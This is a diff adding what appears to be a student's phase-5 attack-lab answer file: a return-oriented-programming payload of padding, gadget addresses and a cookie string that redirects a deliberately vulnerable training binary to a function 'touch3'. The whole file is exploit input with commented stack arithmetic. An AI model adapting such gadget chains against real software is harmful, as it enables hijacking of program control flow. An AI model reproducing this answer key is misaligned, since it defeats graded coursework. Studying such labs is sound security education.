@@ -1,0 +1,31 @@
+/* Phase 5: ROP attack to call touch3 with string pointer */
+/* Cookie string: "3e52dff5" */
+/* 
+   Gadgets:
+   movq %rsp, %rax @ 0x555555555e8d
+   movq %rax, %rdi @ 0x555555555e26
+   popq %rax @ 0x555555555e30
+   movl %eax, %edx @ 0x555555555e9b
+   movl %edx, %ecx @ 0x555555555eec
+   movl %ecx, %esi @ 0x555555555ed1
+   add_xy @ 0x555555555e5f
+   touch3 @ 0x555555555d90
+   
+   Strategy: rsp after gadget1 ret points to gadget2
+   String at offset 0x48 from that point (9 qwords * 8 bytes = 72 = 0x48)
+*/
+
+00 00 00 00 00 00 00 00   /* padding bytes 1-8 */
+00 00 00 00 00 00 00 00   /* padding bytes 9-16 */
+00 00 00 00 00 00 00 00   /* padding bytes 17-24 */
+8d 5e 55 55 55 55 00 00   /* gadget 1: movq %rsp, %rax (rsp points here+8) */
+26 5e 55 55 55 55 00 00   /* gadget 2: movq %rax, %rdi (base addr in rdi) */
+30 5e 55 55 55 55 00 00   /* gadget 3: popq %rax */
+48 00 00 00 00 00 00 00   /* offset 0x48 for string (popped into rax) */
+9b 5e 55 55 55 55 00 00   /* gadget 4: movl %eax, %edx */
+ec 5e 55 55 55 55 00 00   /* gadget 5: movl %edx, %ecx */
+d1 5e 55 55 55 55 00 00   /* gadget 6: movl %ecx, %esi */
+5f 5e 55 55 55 55 00 00   /* gadget 7: add_xy (rdi + rsi -> rax) */
+26 5e 55 55 55 55 00 00   /* gadget 8: movq %rax, %rdi */
+90 5d 55 55 55 55 00 00   /* touch3 */
+33 65 35 32 64 66 66 35 00   /* cookie string "3e52dff5" + null */
